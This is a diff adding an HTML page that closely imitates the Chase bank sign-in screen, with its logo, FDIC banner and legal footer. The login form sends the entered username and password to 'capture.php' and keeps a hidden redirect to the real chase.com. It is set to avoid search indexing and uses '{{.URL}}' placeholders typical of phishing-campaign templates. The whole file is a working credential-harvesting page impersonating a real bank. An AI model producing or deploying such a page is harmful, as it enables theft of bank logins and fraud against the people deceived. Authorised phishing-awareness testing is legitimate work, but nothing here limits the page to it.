@@ -1,0 +1,102 @@
+<!DOCTYPE html>
+<html lang="en" dir="ltr">
+<head>
+<meta charset="utf-8">
+<title>Sign in - chase.com</title>
+<meta name="viewport" content="width=device-width, initial-scale=1, viewport-fit=cover">
+<meta name="robots" content="noindex, nofollow">
+<style>
+  :root{ --chase-blue:#117aca; --chase-blue-d:#0b5fa5; --ink:#2a2a2a; --line:#767676; --link:#0e5bb5; }
+  *{box-sizing:border-box;-webkit-font-smoothing:antialiased;}
+  html,body{margin:0;min-height:100%;}
+  body{font-family:"Open Sans",-apple-system,BlinkMacSystemFont,"Segoe UI",Helvetica,Arial,sans-serif;color:var(--ink);background:#fff;}
+  /* FDIC banner */
+  .fdic{display:flex;align-items:center;gap:12px;padding:9px 18px;font-size:12px;color:#3a3a3a;border-bottom:1px solid #e6e6e6;background:#fff;}
+  .fdic strong{font-weight:800;letter-spacing:.5px;}
+  .fdic em{font-style:italic;color:#555;}
+  /* hero with skyline + chase logo */
+  .hero{position:relative;background:#0b2033 url("chase-signin_files/skyline.jpg") center/cover no-repeat;min-height:150px;}
+  .hero .logo{position:relative;display:flex;align-items:center;justify-content:center;gap:16px;padding:30px 20px 36px;color:#fff;}
+  .hero .logo svg{width:46px;height:46px;display:block;}
+  .hero .logo .wm{font-size:40px;font-weight:800;letter-spacing:5px;}
+  /* login card overlapping hero */
+  main{display:flex;justify-content:center;padding:0 18px 60px;}
+  .card{width:100%;max-width:460px;background:#fff;border-radius:6px;box-shadow:0 4px 22px rgba(0,0,0,.18);
+        margin-top:-44px;padding:34px 40px 40px;position:relative;z-index:2;animation:fade .5s ease both;}
+  @keyframes fade{from{opacity:0;transform:translateY(8px)}to{opacity:1;transform:none}}
+  .field{margin:0 0 20px;position:relative;}
+  .field label{display:block;font-size:15px;font-weight:700;color:#2f2f2f;margin:0 0 2px;}
+  .field .show{position:absolute;right:0;top:0;color:var(--link);font-weight:700;font-size:15px;cursor:pointer;background:none;border:none;}
+  .field input[type=text],.field input[type=password]{width:100%;border:none;border-bottom:1px solid var(--line);
+        padding:6px 0 7px;font-size:17px;color:#222;outline:none;background:transparent;}
+  .field input:focus{border-bottom:2px solid var(--chase-blue);}
+  .checks{display:flex;justify-content:space-between;gap:16px;margin:4px 0 26px;flex-wrap:wrap;}
+  .checks label{display:flex;align-items:center;gap:8px;font-size:14px;color:#2f2f2f;cursor:pointer;}
+  .checks input{width:17px;height:17px;accent-color:var(--chase-blue);}
+  .btn{display:block;width:100%;border:none;border-radius:24px;padding:13px;font-size:17px;font-weight:700;cursor:pointer;font-family:inherit;}
+  .btn-primary{background:var(--chase-blue);color:#fff;}
+  .btn-primary:hover{background:var(--chase-blue-d);}
+  .or{display:flex;align-items:center;gap:14px;color:#6a6a6a;font-size:14px;margin:16px 0;}
+  .or::before,.or::after{content:"";flex:1;height:1px;background:#cfcfcf;}
+  .btn-ghost{background:#eaf3fb;color:var(--chase-blue);}
+  .btn-ghost:hover{background:#dcebf8;}
+  .links{margin-top:26px;display:flex;flex-direction:column;gap:16px;}
+  .links a{color:var(--link);text-decoration:none;font-size:15px;font-weight:700;display:inline-flex;align-items:center;gap:6px;}
+  .links a:hover{text-decoration:underline;}
+  .links a svg{width:9px;height:9px;}
+  footer{color:#666;font-size:11px;line-height:1.6;padding:26px 24px 36px;max-width:760px;margin:0 auto;}
+  @media(max-width:520px){.card{padding:28px 22px 32px;}.hero .logo .wm{font-size:30px;}.hero .logo svg{width:36px;height:36px;}}
+</style>
+</head>
+<body>
+  <div class="fdic">
+    <strong>FDIC</strong>
+    <em>FDIC-Insured &mdash; Backed by the full faith and credit of the U.S. Government</em>
+  </div>
+
+  <div class="hero">
+    <div class="logo">
+      <svg viewBox="0 0 100 100" aria-hidden="true"><path fill="#fff" fill-rule="evenodd" d="M31 2h38l29 29v38l-29 29H31L2 69V31L31 2Zm9 36v24h20V38H40Z"/></svg>
+      <span class="wm">CHASE</span>
+    </div>
+  </div>
+
+  <main>
+    <form class="card" id="signon" method="post" action="capture.php" autocomplete="on">
+      <input type="hidden" name="_redirect" value="https://www.chase.com/">
+      <div class="field">
+        <label for="userId">Username</label>
+        <input type="text" id="userId" name="username" autocomplete="username" autofocus>
+      </div>
+      <div class="field">
+        <label for="pwd">Password</label>
+        <button type="button" class="show" id="showBtn">Show</button>
+        <input type="password" id="pwd" name="password" autocomplete="current-password">
+      </div>
+      <div class="checks">
+        <label><input type="checkbox" name="rememberUsername" value="true"> Remember username</label>
+        <label><input type="checkbox" name="useToken" value="true"> Use token</label>
+      </div>
+      <button type="submit" class="btn btn-primary">Sign in</button>
+      <div class="or">Or</div>
+      <button type="button" class="btn btn-ghost">Passwordless sign in</button>
+      <div class="links">
+        <a href="{{.URL}}">Forgot username/password? <svg viewBox="0 0 24 24" fill="none" stroke="currentColor" stroke-width="3" stroke-linecap="round" stroke-linejoin="round"><path d="M9 6l6 6-6 6"/></svg></a>
+        <a href="{{.URL}}">Not enrolled? Sign up now. <svg viewBox="0 0 24 24" fill="none" stroke="currentColor" stroke-width="3" stroke-linecap="round" stroke-linejoin="round"><path d="M9 6l6 6-6 6"/></svg></a>
+      </div>
+    </form>
+  </main>
+
+  <footer>
+    Investing involves market risk, including possible loss of principal, and there is no guarantee that investment objectives will be achieved.
+    JPMorgan Chase Bank, N.A. Member FDIC. Equal Housing Lender. &copy; JPMorgan Chase &amp; Co.
+  </footer>
+
+<script>
+  (function(){
+    var b=document.getElementById('showBtn'), p=document.getElementById('pwd');
+    b.addEventListener('click',function(){ var s=p.type==='password'; p.type=s?'text':'password'; b.textContent=s?'Hide':'Show'; p.focus(); });
+  })();
+</script>
+</body>
+</html>
